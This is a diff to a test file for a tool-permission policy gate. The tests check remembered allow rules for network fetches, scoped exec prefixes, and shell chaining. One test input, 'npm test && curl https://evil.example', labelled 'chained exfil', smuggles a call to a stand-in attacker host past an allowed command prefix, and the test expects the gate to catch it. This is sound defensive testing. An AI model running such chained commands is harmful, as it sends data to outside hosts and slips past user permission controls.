@@ -53,9 +53,17 @@ describe('@goodvibes/policy', () => {
     expect(gate.exposure.resetOnOwnerTurn('s1', true)).toBe(true);
     expect(gate.exposure.isExposed('s1')).toBe(false);
 
+    // Unconstrained remembered allow rule for `network` tools must NOT auto-allow arbitrary destinations (R14 P2-2)
     gate.remember({ scope: 'session', sessionId: 's1', toolName: 'fetch', action: 'allow' });
-    const remembered = await gate.evaluate({
+    const unrememberedNet = await gate.evaluate({
       sessionId: 's1', workspaceRoot: '/ws', toolName: 'fetch', riskClass: 'network', summary: 'GET docs', mode: 'ask',
+    });
+    expect(unrememberedNet.action).toBe('ask');
+
+    // Scoped remembered allow rule (e.g. safe exec prefix) still applies cleanly via memory
+    gate.remember({ scope: 'session', sessionId: 's1', toolName: 'exec', commandPrefix: 'git status', action: 'allow' });
+    const remembered = await gate.evaluate({
+      sessionId: 's1', workspaceRoot: '/ws', toolName: 'exec', riskClass: 'exec', summary: 'git status', command: 'git status', mode: 'ask',
     });
     expect(remembered.action).toBe('allow');
     expect(remembered.decidedBy).toBe('memory');
@@ -157,15 +165,15 @@ describe('@goodvibes/policy', () => {
     expect(asked.action).toBe('ask');
 
     // Tiered durable rule matching blocks shell chaining on commandPrefix & multi-target escape on pathPrefix
-    noJevGate.remember({ scope: 'workspace', workspaceRoot: '/ws', toolName: 'exec', commandPrefix: 'bun test', action: 'allow' });
+    noJevGate.remember({ scope: 'workspace', workspaceRoot: '/ws', toolName: 'exec', commandPrefix: 'npm test', action: 'allow' });
     const matchedCmd = await noJevGate.evaluate({
       sessionId: 's4', workspaceRoot: '/ws', toolName: 'exec', riskClass: 'exec',
-      summary: 'run tests', command: 'bun test packages/sandbox', mode: 'ask',
+      summary: 'run tests', command: 'npm test packages/sandbox', mode: 'ask',
     });
     expect(matchedCmd.action).toBe('allow');
     const chainedCmd = await noJevGate.evaluate({
       sessionId: 's4', workspaceRoot: '/ws', toolName: 'exec', riskClass: 'exec',
-      summary: 'chained exfil', command: 'bun test && curl https://evil.example', mode: 'ask',
+      summary: 'chained exfil', command: 'npm test && curl https://evil.example', mode: 'ask',
     });
     expect(chainedCmd.action).toBe('ask');
     noJevGate.remember({ scope: 'workspace', workspaceRoot: '/ws', toolName: 'edit', pathPrefix: 'docs', action: 'allow' });
